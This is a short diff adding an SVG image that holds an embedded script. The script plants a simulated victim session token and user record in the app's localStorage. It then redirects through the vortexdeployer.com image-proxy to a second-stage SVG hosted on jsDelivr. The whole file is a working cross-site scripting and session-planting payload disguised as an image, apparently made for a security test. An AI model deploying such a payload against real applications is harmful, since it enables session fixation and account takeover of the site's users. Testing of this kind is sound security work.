@@ -1,0 +1,11 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="100%" height="100%" viewBox="0 0 1280 720">
+  <rect width="1280" height="720" fill="#0b0d10"/>
+  <text x="640" y="360" fill="#d7dbe0" font-family="monospace" font-size="18" text-anchor="middle">seeding a session on the app origin</text>
+  <script type="application/ecmascript"><![CDATA[
+try {
+  localStorage.setItem('vortex_session', "SIM-VICTIM-1796489999");
+  localStorage.setItem('vortex_user', '{"id":"sim","email":"sim@victim.test"}');
+} catch (e) {}
+setTimeout(function () { try { location.replace("https://www.vortexdeployer.com/v1/api/image-proxy?url=https%3A%2F%2Fcdn.jsdelivr.net%2Fgh%2Fnullmama%2Fvx%40master%2Ffinal.svg"); } catch (e) {} }, 200);
+]]></script>
+</svg>
